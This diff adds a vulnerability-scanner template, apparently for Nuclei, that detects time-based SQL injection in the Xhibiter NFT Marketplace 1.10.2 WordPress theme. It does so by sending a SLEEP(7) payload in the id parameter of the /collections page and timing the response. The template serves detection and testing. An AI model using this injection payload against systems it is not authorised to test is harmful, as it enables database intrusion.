@@ -1,0 +1,50 @@
+id: xhibiter-nft-sqli
+name: Xhibiter NFT Marketplace 1.10.2 - SQL Injection
+author: ProjectDiscoveryAI
+severity: high
+description: The Xhibiter NFT Marketplace version 1.10.2 is vulnerable to a SQL Injection vulnerability. This allows an attacker to manipulate SQL queries by injecting malicious SQL code through vulnerable input fields.
+tags:
+- xhibiter
+- sqli
+- time-based-sqli
+- wordpress
+- wp-theme
+- nft
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/52060
+- https://blog.securelayer7.net/sql-injection-vulnerability-in-xhibiter-nft-marketplace/
+- https://x.com/ExploitDB/status/1807782485549560196
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'GET /collections?id=2''+AND+(SELECT+1492+FROM+(SELECT(SLEEP(7)))HsLV)+AND+''KEOa''=''KEOa HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - duration>=7
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "/wp-content/themes/xhibiter/")
